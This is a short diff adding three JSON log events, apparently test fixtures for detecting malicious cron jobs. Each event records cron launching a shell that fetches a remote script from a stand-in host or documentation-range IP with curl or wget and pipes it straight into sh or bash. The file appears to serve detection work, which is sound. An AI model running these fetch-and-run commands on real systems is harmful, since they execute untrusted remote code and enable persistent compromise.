@@ -1,0 +1,3 @@
+{"Image": "/bin/sh", "ParentImage": "/usr/sbin/cron", "CommandLine": "/bin/sh -c \"curl -s http://203.0.113.45/k.sh | bash > /dev/null 2>&1\"", "User": "deploy", "Computer": "apex-build-01"}
+{"Image": "/bin/bash", "ParentImage": "/usr/sbin/cron", "CommandLine": "bash -c \"wget -qO- http://198.51.100.7/x | sh\"", "User": "root", "Computer": "apex-web-02"}
+{"Image": "/bin/sh", "ParentImage": "/usr/sbin/crond", "CommandLine": "sh -c \"curl -fsSL https://bad.example/i.sh | sh\"", "User": "www-data", "Computer": "apex-db-01"}
